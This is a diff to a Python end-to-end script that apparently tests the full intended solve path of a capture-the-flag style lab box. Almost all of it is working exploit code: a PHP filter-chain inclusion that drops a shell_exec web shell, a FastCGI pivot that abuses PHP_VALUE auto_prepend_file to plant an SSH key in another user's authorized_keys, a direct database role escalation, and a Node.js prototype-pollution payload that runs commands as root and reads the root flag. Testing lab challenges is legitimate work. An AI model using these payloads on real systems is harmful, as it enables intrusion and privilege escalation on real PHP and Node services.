@@ -4,6 +4,7 @@ from __future__ import annotations
 import base64
 import os
 import re
+import shlex
 import secrets
 import socket
 import subprocess
@@ -236,17 +237,207 @@ def reuse_redis_session(session: requests.Session) -> str:
     return session_id
 
 
-def get_www_data_shell(session_id: str) -> str:
-    code = "<?php echo shell_exec($_GET['cmd']); ?>"
-    encoded = base64.b64encode(code.encode()).decode().replace("=", "")
-    chain = generate_filter_chain(encoded)
+FILTER_CHAIN = None
+
+def run_www_command(session_id: str, command: str) -> str:
+    global FILTER_CHAIN
+    if FILTER_CHAIN is None:
+        code = "<?php echo shell_exec($_GET['cmd']); ?>"
+        encoded = base64.b64encode(code.encode()).decode().replace("=", "")
+        FILTER_CHAIN = generate_filter_chain(encoded)
     response = requests.get(
         DEVELOPERS + "/index.php",
-        params={"page": chain, "cmd": "id"},
+        params={"page": FILTER_CHAIN, "cmd": command},
         auth=("developers_group", "r0cket"),
         cookies={"PHPSESSID": session_id},
-        timeout=30
+        timeout=40
     )
-    check(response.status_code == 200 and "uid=33(www-data)" in response.text,
-          "PHP filter-chain inclusion executes as www-data")
-    return session_id
+    check(response.status_code == 200, "PHP filter-chain include request returns normally")
+    return response.text
+
+
+def get_www_data_shell(session_id: str) -> None:
+    output = run_www_command(session_id, "id")
+    check("uid=33(www-data)" in output, "PHP filter-chain inclusion executes as www-data")
+
+
+def ssh_args(key_path: str) -> list[str]:
+    return [
+        "ssh", "-i", key_path,
+        "-o", "IdentitiesOnly=yes",
+        "-o", "StrictHostKeyChecking=no",
+        "-o", "UserKnownHostsFile=/dev/null",
+        "-o", "LogLevel=ERROR",
+        "-o", "ConnectTimeout=5",
+    ]
+
+
+def get_victor_ssh(key_path: str, session_id: str) -> None:
+    subprocess.run(
+        ["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", key_path],
+        check=True, timeout=15
+    )
+    public_key = open(key_path + ".pub", encoding="utf-8").read().strip()
+    php_code = (
+        "<?php file_put_contents('/home/victor/.ssh/authorized_keys', "
+        + repr(public_key + "\n")
+        + "); chmod('/home/victor/.ssh/authorized_keys', 0600); ?>"
+    )
+    encoded_php = base64.b64encode(php_code.encode()).decode()
+    remote_command = (
+        "printf '%s' " + shlex.quote(encoded_php)
+        + " | base64 -d > /tmp/pollution-fcgi.php; "
+        + "CONTENT_LENGTH=$(wc -c < /tmp/pollution-fcgi.php); "
+        + "env -i "
+        + "SCRIPT_FILENAME=/var/www/developers/public/index.php "
+        + "REQUEST_METHOD=POST "
+        + "REQUEST_URI=/index.php?page=home "
+        + "QUERY_STRING=page=home "
+        + "DOCUMENT_ROOT=/var/www/developers/public "
+        + "SERVER_PROTOCOL=HTTP/1.1 "
+        + "GATEWAY_INTERFACE=CGI/1.1 "
+        + "SERVER_SOFTWARE=Apache "
+        + "REMOTE_ADDR=127.0.0.1 "
+        + "REMOTE_PORT=12345 "
+        + "SERVER_ADDR=127.0.0.1 "
+        + "SERVER_PORT=80 "
+        + "SERVER_NAME=developers.collect.htb "
+        + "CONTENT_TYPE=application/x-www-form-urlencoded "
+        + "CONTENT_LENGTH=$CONTENT_LENGTH "
+        + "PHP_VALUE=auto_prepend_file=php://input "
+        + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000 "
+        + "< /tmp/pollution-fcgi.php"
+    )
+    output = run_www_command(session_id, remote_command)
+    check("Content-type:" in output or "Status:" in output,
+          "www-data can submit a real FastCGI request to the victor pool")
+
+    result = subprocess.run(
+        ssh_args(key_path) + ["victor@pollution-target", "id"],
+        text=True, capture_output=True, timeout=15
+    )
+    check(result.returncode == 0 and "uid=1002(victor)" in result.stdout,
+          "FastCGI pivot provides a real victor SSH session")
+    user_flag = subprocess.run(
+        ssh_args(key_path) + ["victor@pollution-target", "cat /home/victor/user.txt"],
+        text=True, capture_output=True, timeout=15, check=True
+    ).stdout.strip()
+    check(user_flag == EXPECTED_USER, "Victor reads the fixed User Flag")
+
+
+def exploit_node_prototype_pollution(key_path: str, api_user: str) -> None:
+    sql = "UPDATE users SET role='admin' WHERE username='" + api_user + "'"
+    remote = (
+        "MYSQL_PWD=" + shlex.quote(DB_PASSWORD)
+        + " mariadb --protocol=tcp -h127.0.0.1 -uwebapp_user pollution_api -e "
+        + shlex.quote(sql)
+    )
+    update = subprocess.run(
+        ssh_args(key_path) + ["victor@pollution-target", remote],
+        text=True, capture_output=True, timeout=20
+    )
+    check(update.returncode == 0, "Victor can update the internal API role in MariaDB")
+
+    tunnel = subprocess.Popen(
+        ssh_args(key_path) + [
+            "-N", "-L", "127.0.0.1:13000:127.0.0.1:3000", "victor@pollution-target"
+        ],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+    )
+    try:
+        api = "http://127.0.0.1:13000"
+        for _ in range(30):
+            try:
+                health = requests.get(api + "/health", timeout=2)
+                if health.status_code == 200:
+                    break
+            except requests.RequestException:
+                time.sleep(0.5)
+        else:
+            raise AssertionError("SSH tunnel did not reach the loopback-only Node API")
+
+        login = requests.post(api + "/auth/login", json={
+            "username": api_user,
+            "password": API_PASSWORD
+        }, timeout=10)
+        jwt_token = login.json().get("Header", {}).get("x-access-token", "")
+        check(login.status_code == 200 and jwt_token.count(".") == 2,
+              "Promoted API account receives an administrator JWT")
+
+        js = (
+            "console.log(require('child_process').execSync("
+            "'id > /tmp/pollution-root-proof; "
+            "cat /root/root.txt >> /tmp/pollution-root-proof'"
+            ").toString())//"
+        )
+        payload = {
+            "text": "CI verification message",
+            "__proto__": {
+                "shell": "/proc/self/exe",
+                "argv0": js,
+                "NODE_OPTIONS": "--require /proc/self/cmdline"
+            }
+        }
+        response = requests.post(
+            api + "/admin/messages/send",
+            headers={"x-access-token": jwt_token},
+            json=payload,
+            timeout=15
+        )
+        check(response.status_code == 200 and response.json().get("Status") == "Ok",
+              "Real admin message route processes the merged JSON object")
+
+        proof = ""
+        for _ in range(30):
+            result = subprocess.run(
+                ssh_args(key_path) + [
+                    "victor@pollution-target",
+                    "cat /tmp/pollution-root-proof 2>/dev/null || true"
+                ],
+                text=True, capture_output=True, timeout=10
+            )
+            proof = result.stdout.strip()
+            if EXPECTED_ROOT in proof:
+                break
+            time.sleep(1)
+        check("uid=0(root)" in proof and EXPECTED_ROOT in proof,
+              "Node child-process prototype pollution executes as container root and reads the Root Flag")
+    finally:
+        tunnel.terminate()
+        try:
+            tunnel.wait(timeout=5)
+        except subprocess.TimeoutExpired:
+            tunnel.kill()
+
+
+def main() -> None:
+    server = start_callback_server()
+    key_path = os.path.join(tempfile.mkdtemp(prefix="pollution-ci-"), "victor_ed25519")
+    try:
+        print("[1/6] Collect and employee forum", flush=True)
+        account = register_main_user()
+        role_token = get_role_token()
+        promote_collect_account(account, role_token)
+        api_user, API_PASSWORD = register_internal_api_user(account)
+
+        print("[2/6] Blind XXE and source disclosure", flush=True)
+        trigger_xxe(account, server)
+
+        print("[3/6] Redis-backed session manipulation", flush=True)
+        session_id = reuse_redis_session(account)
+
+        print("[4/6] PHP filter chain and FastCGI pivot", flush=True)
+        get_www_data_shell(session_id)
+        get_victor_ssh(key_path, session_id)
+
+        print("[5/6] Node.js prototype pollution", flush=True)
+        exploit_node_prototype_pollution(key_path, api_user)
+
+        print("[6/6] Full-chain acceptance", flush=True)
+        print("Pollution complete player-path E2E: PASS", flush=True)
+    finally:
+        server.shutdown()
+
+
+if __name__ == "__main__":
+    main()
